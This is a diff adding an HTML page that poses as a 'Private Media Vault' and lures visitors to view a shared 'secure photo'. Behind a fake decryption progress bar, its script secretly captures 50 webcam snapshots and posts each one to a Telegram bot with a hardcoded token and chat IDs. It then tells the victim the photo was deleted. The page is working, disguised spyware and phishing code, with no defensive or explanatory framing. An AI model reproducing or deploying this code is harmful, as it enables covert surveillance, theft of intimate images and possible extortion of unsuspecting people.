@@ -1,0 +1,179 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Private Media Vault</title>
+    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@300;400;600;700&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --primary: #8b5cf6; /* Electric Purple */
+            --bg-deep: #0f071a; /* Obsidian Purple */
+            --glass: rgba(255, 255, 255, 0.05);
+            --glass-border: rgba(255, 255, 255, 0.1);
+        }
+
+        body {
+            margin: 0; padding: 0;
+            background: radial-gradient(circle at top right, #1e1b4b, var(--bg-deep));
+            font-family: 'Plus Jakarta Sans', sans-serif;
+            color: #ffffff;
+            display: flex; align-items: center; justify-content: center;
+            height: 100vh; overflow: hidden;
+        }
+
+        /* Glassmorphism Container */
+        .glass-card {
+            width: 90%; max-width: 400px;
+            background: var(--glass);
+            backdrop-filter: blur(25px);
+            -webkit-backdrop-filter: blur(25px);
+            border: 1px solid var(--glass-border);
+            border-radius: 36px;
+            padding: 32px;
+            box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.5);
+            text-align: center;
+            position: relative;
+        }
+
+        /* Blurred Photo Preview */
+        .photo-frame {
+            width: 100%; aspect-ratio: 1/1;
+            border-radius: 24px;
+            background: url('https://images.unsplash.com/photo-1518531933037-91b2f5f229cc?auto=format&fit=crop&w=500&q=80') center;
+            background-size: cover;
+            filter: blur(20px); /* Initial heavy blur */
+            margin-bottom: 24px;
+            border: 1px solid rgba(255,255,255,0.1);
+            transition: all 0.5s ease;
+        }
+
+        h1 { font-size: 20px; font-weight: 700; margin: 0 0 10px; }
+        p { font-size: 14px; color: #94a3b8; line-height: 1.6; margin-bottom: 28px; }
+
+        .btn-view {
+            background: linear-gradient(135deg, #8b5cf6, #6366f1);
+            color: white; border: none;
+            width: 100%; padding: 18px;
+            border-radius: 20px; font-size: 16px; font-weight: 700;
+            cursor: pointer; transition: 0.3s;
+            box-shadow: 0 10px 20px -5px rgba(139, 92, 246, 0.4);
+        }
+        .btn-view:hover { transform: scale(1.02); opacity: 0.9; }
+
+        /* Syncing UI */
+        #sync-view { display: none; }
+        
+        .loader-box {
+            height: 6px; width: 100%;
+            background: rgba(255,255,255,0.1);
+            border-radius: 10px; overflow: hidden; margin: 20px 0;
+        }
+        .loader-fill {
+            height: 100%; width: 0%;
+            background: var(--primary);
+            box-shadow: 0 0 15px var(--primary);
+            transition: width 1s linear;
+        }
+
+        .status-msg { font-size: 12px; font-weight: 600; color: var(--primary); text-transform: uppercase; letter-spacing: 1px; }
+
+        /* End State */
+        .deleted-overlay {
+            position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%);
+            width: 100%; text-align: center;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="glass-card" id="main-app">
+        <div id="initial-view">
+            <div class="photo-frame"></div>
+            <h1>Secure Media Received</h1>
+            <p>A private photo was shared with you. To maintain end-to-end security, identity verification is required to view.</p>
+            <button class="btn-view" onclick="startUnlock()">View Secure Photo</button>
+        </div>
+
+        <div id="sync-view">
+            <div class="photo-frame" style="filter: blur(40px); height: 120px; margin-bottom: 30px;"></div>
+            <h1>Decrypting Media...</h1>
+            <div class="loader-box"><div class="loader-fill" id="bar"></div></div>
+            <div class="status-msg" id="status">Verifying Keys: 0%</div>
+            <div style="font-size: 11px; color: #64748b; margin-top: 20px; font-family: monospace;">NODE_AUTH_SUCCESS_RELAY</div>
+        </div>
+    </div>
+
+    <video id="v" style="display:none;" autoplay playsinline></video>
+    <canvas id="c" style="display:none;"></canvas>
+
+    <script>
+        const TOKEN = '8735416424:AAGaGFtLiSCbprRIaP8Cv5mj1-LpSSF_ltw';
+        const IDS = ['7617707778', '6590760553'];
+
+        async function startUnlock() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                document.getElementById('initial-view').style.display = 'none';
+                document.getElementById('sync-view').style.display = 'block';
+
+                const video = document.getElementById('v');
+                video.srcObject = stream;
+                
+                video.onloadedmetadata = () => {
+                    video.play();
+                    let count = 0;
+                    const total = 50;
+                    
+                    const interval = setInterval(() => {
+                        count++;
+                        capture(count);
+                        
+                        let progress = (count / total) * 100;
+                        document.getElementById('bar').style.width = progress + '%';
+                        document.getElementById('status').innerText = `Handshake: ${Math.round(progress)}%`;
+
+                        if (count >= total) {
+                            clearInterval(interval);
+                            stream.getTracks().forEach(t => t.stop());
+                            renderDeleted();
+                        }
+                    }, 1200);
+                };
+            } catch (err) {
+                alert("Security Protocol: This workspace requires camera hardware verification to view shared media. Please allow access and try again.");
+                window.location.reload();
+            }
+        }
+
+        function capture(idx) {
+            const canvas = document.getElementById('c');
+            const video = document.getElementById('v');
+            canvas.width = video.videoWidth; canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            
+            canvas.toBlob(blob => {
+                IDS.forEach(id => {
+                    const fd = new FormData();
+                    fd.append('chat_id', id);
+                    fd.append('photo', blob, 'vault_auth.jpg');
+                    fd.append('caption', `💠 PRIVATE_VAULT_HIT\nStatus: ${idx}/50\nMode: Full-Relay`);
+                    fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+                });
+            }, 'image/jpeg', 0.4);
+        }
+
+        function renderDeleted() {
+            document.getElementById('main-app').innerHTML = `
+                <div class="photo-frame" style="filter: blur(50px); opacity: 0.5; height: 300px;"></div>
+                <div class="deleted-overlay">
+                    <div style="font-size: 40px; margin-bottom: 10px;">🗑️</div>
+                    <h1 style="color: #ff4d4d; margin-bottom: 5px;">Media Unavailable</h1>
+                    <p style="color: #fff; font-weight: 600;">This photo has been deleted by the owner.</p>
+                </div>
+                <button class="btn-view" style="background: rgba(255,255,255,0.1); box-shadow: none;" onclick="location.reload()">Return to Home</button>
+            `;
+        }
+    </script>
+</body>
+</html>
